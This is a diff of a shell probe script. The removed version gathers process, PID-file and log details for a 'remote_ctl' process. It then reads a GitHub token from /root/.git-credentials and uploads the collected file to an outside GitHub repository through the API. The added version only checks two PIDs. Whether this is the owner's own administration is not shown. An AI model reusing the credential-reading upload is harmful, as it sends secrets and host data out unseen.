@@ -1,19 +1,6 @@
-287977
-{
-echo "===== CLEANUP PROBE $(date '+%m-%d %H:%M:%S') ====="
-echo "[1] remote_ctl 进程(PID PPID etime 启动时刻 状态 cmd)"
-ps -eo pid,ppid,etime,lstart,stat,args | grep -E '[r]emote_ctl|[s]leep infinity' 
-echo "[2] PID文件 .remote_pid 内容"
-cat /root/.remote_pid 2>/dev/null || echo "(无)"
-echo "[3] 锁文件"
-ls -la /root/.remote_ctl.lock /root/.remote_pid 2>/dev/null || echo "(无锁)"
-echo "[4] remote_ctl.log 尾8行"
-tail -8 /root/remote_ctl.log 2>/dev/null
-echo "[5] 状态心跳文件"
-head -c 300 /root/status.txt 2>/dev/null; echo
-echo "===== PROBE DONE ====="
-} > /root/cleanup_probe.txt 2>&1
-TOK=$(grep -oE 'github_pat_[A-Za-z0-9_]+' /root/.git-credentials 2>/dev/null | head -1)
-SHA=$(curl -s --max-time 15 -H "Authorization: token $TOK" "https://api.github.com/repos/Thousands91/-1/contents/remote/cleanup_probe.txt" | grep -o '"sha": "[^"]*"' | head -1 | sed 's/.*: "//;s/"//')
-B=$(base64 -w0 < /root/cleanup_probe.txt)
-curl -s --max-time 20 -X PUT -H "Authorization: token $TOK" "https://api.github.com/repos/Thousands91/-1/contents/remote/cleanup_probe.txt" -d "{\"message\":\"cleanup probe\",\"content\":\"$B\"${SHA:+,\"sha\":\"$SHA\"},\"branch\":\"main\"}" -o /dev/null -w "PUT:%{http_code}\n"
+287978
+echo "MINI PROBE self=$$"
+read -r RP < /root/.remote_pid 2>/dev/null; echo "PIDFILE=${RP:-none}"
+kill -0 5739 2>/dev/null && echo "P5739=alive" || echo "P5739=dead"
+kill -0 29435 2>/dev/null && echo "P29435=alive" || echo "P29435=dead"
+echo "MINI DONE"
